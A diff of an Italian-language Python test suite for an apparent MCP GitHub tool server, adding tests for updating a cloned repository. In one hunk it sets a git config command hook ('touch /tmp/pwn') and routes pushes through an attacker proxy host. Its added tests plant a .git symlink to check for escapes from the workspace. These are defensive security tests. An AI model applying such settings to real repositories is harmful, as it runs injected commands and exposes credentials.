@@ -77,6 +77,7 @@ async def esegui(k):
         "cambiato dopo la conferma" in t and log_remoto("andrea/progetto")[0] == "Aggiunge nuovo.txt|Assistente MCP",
         t,
     )
+    await _aggiornamento(gh, testo)
     for chiave, valore in (("core.fsmonitor", "touch /tmp/pwn"), ("http.proxy", "http://attaccante:8080")):
         await gh("terminale_esegui", comando=f"git config {chiave} '{valore}'", cartella="progetto")
         t = testo(await gh("github_push", cartella="progetto"))
@@ -144,3 +145,65 @@ async def esegui(k):
     )
     t = testo(await call("github_crea_pull_request", repo="andrea/segreto", ramo="x", titolo="y"))
     check("github: pull request su repository non autorizzato rifiutata", "non è tra quelli autorizzati" in t, t)
+
+
+async def _aggiornamento(gh, testo):
+    """github_clona su un repository già clonato: scarica le novità senza perdere nulla di locale."""
+    import subprocess
+
+    def g(*a, cwd):
+        subprocess.run(
+            ["git", "-c", "user.name=Altro", "-c", "user.email=a@b.it", *a], cwd=cwd, check=True, capture_output=True
+        )
+
+    remoto, altrove = f"file://{S}/remoti/andrea/progetto.git", S / "altrove"
+    g("clone", "-q", remoto, str(altrove), cwd=S)
+
+    def pubblica(nome, contenuto, messaggio):
+        (altrove / nome).write_text(contenuto)
+        g("add", "-A", cwd=altrove)
+        g("commit", "-q", "-m", messaggio, cwd=altrove)
+        g("push", "-q", "origin", "HEAD:main", cwd=altrove)
+
+    await gh("github_clona", repo="andrea/progetto", cartella="copia")
+    copia = DATA / "workspace" / "gh" / "copia"
+    t = testo(await gh("github_clona", repo="andrea/progetto", cartella="copia"))
+    check("github: aggiornamento senza novità", "già aggiornato" in t, t)
+    pubblica("da_altri.txt", "uno\n", "Novita dagli altri")
+    # un collegamento in .git non deve far scrivere il server fuori dal workspace
+    fuori = S / "fuori.txt"
+    fuori.write_text("intatto")
+    (copia / ".git" / "FETCH_HEAD").unlink(missing_ok=True)
+    (copia / ".git" / "FETCH_HEAD").symlink_to(fuori)
+    t = testo(await gh("github_clona", repo="andrea/progetto", cartella="copia"))
+    check(
+        "github: .git manomesso, niente scritto fuori dal workspace", fuori.read_text() == "intatto", fuori.read_text()
+    )
+    (copia / ".git" / "FETCH_HEAD").unlink(missing_ok=True)
+    t2 = testo(await gh("github_clona", repo="andrea/progetto", cartella="copia"))
+    check(
+        "github: aggiornamento con le novità",
+        "Novita dagli altri" in t + t2 and (copia / "da_altri.txt").read_text() == "uno\n",
+        (t, t2),
+    )
+    resti = subprocess.run(["grep", "-rl", "gh-test-token", str(copia / ".git")], capture_output=True, text=True).stdout
+    check(
+        "github: aggiornamento senza lasciare token né file temporanei",
+        not resti and not list(DATA.glob("git-*")) and not list((copia.parent / ".tmp").glob("git-*")),
+        resti,
+    )
+    pubblica("da_altri.txt", "due\n", "Seconda novita")
+    (copia / "da_altri.txt").write_text("modifica mia\n")
+    t = testo(await gh("github_clona", repo="andrea/progetto", cartella="copia"))
+    check(
+        "github: aggiornamento che toccherebbe modifiche locali: non cambia nulla",
+        "non ho cambiato nulla" in t and (copia / "da_altri.txt").read_text() == "modifica mia\n",
+        t,
+    )
+    await gh("github_commit", cartella="copia", messaggio="Mio")
+    t = testo(await gh("github_clona", repo="andrea/progetto", cartella="copia"))
+    check("github: commit da entrambe le parti: spiega come unirli", "git merge origin/main" in t, t)
+    t = testo(await gh("github_clona", repo="andrea/altro-uno", cartella="copia"))
+    check("github: aggiornamento con un altro repository rifiutato", "un altro repository" in t, t)
+    g("reset", "-q", "--hard", "HEAD~2", cwd=altrove)
+    g("push", "-q", "--force", "origin", "HEAD:main", cwd=altrove)  # rimette il remoto com'era per i test successivi
